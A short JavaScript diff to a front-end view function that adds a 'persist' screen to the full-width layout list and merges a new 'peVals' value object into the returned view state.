-    var ws = s.screen === 'email' || s.screen === 'upd' || s.screen === 'cases' || s.screen === 'findings' || s.screen === 'remote' || (s.screen === 'settings' && (s.setTab === 'online' || s.setTab === 'itp')) || s.screen === 'itwiz';
+    var ws = s.screen === 'email' || s.screen === 'upd' || s.screen === 'cases' || s.screen === 'findings' || s.screen === 'remote' || s.screen === 'persist' || (s.screen === 'settings' && (s.setTab === 'online' || s.setTab === 'itp')) || s.screen === 'itwiz';
     var shellVals = { mainWs: ws ? 'yes' : 'no', mainStyle: 'flex: 1; min-width: 0; min-height: 0; box-sizing: border-box; display: flex; flex-direction: column; ' + (ws ? 'overflow: hidden; padding: 0; gap: 0;' : 'overflow-y: auto; padding: 28px 32px; gap: 24px;'),
       setRootStyle: (s.setTab === 'online' || s.setTab === 'itp') ? 'flex: 1; min-height: 0; display: flex; flex-direction: column; gap: 16px; padding: 24px 28px; box-sizing: border-box;' : 'display: flex; flex-direction: column; gap: 20px;' };
-    return Object.assign(eVals, fVals, olVals, shellVals, uVals, cmVals, fdVals, itVals, raVals, {
+    return Object.assign(eVals, fVals, olVals, shellVals, uVals, cmVals, fdVals, itVals, raVals, peVals, {
       internal: internal, windowTitle: titles[s.screen] + (internal ? ' - Internal edition' : ''),
       toast: s.toast, closeToast: function () { self.setState({ toast: '' }); },
       navMain: navMain, navMore: navMore,
